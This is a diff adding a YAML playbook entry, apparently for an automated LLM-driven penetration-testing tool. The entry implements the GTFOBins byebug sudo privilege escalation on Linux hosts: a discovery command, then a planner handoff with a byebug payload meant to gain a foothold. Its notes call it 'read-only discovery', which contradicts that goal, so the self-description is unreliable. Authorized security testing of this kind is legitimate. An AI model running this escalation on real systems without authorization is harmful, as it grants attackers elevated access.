@@ -1,0 +1,31 @@
+id: gtfobins-byebug-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins byebug sudo escape on authorized {host}. Read-only discovery."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v byebug; ls -l $(command -v byebug) 2>/dev/null
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: "byebug --no-stop /path/to/script.rb"
+      inverse: 'shell-only, no persistent changes'
+      objective: 'Authorize byebug sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
+# Auto-generated from GTFOBins on 2026-12-13
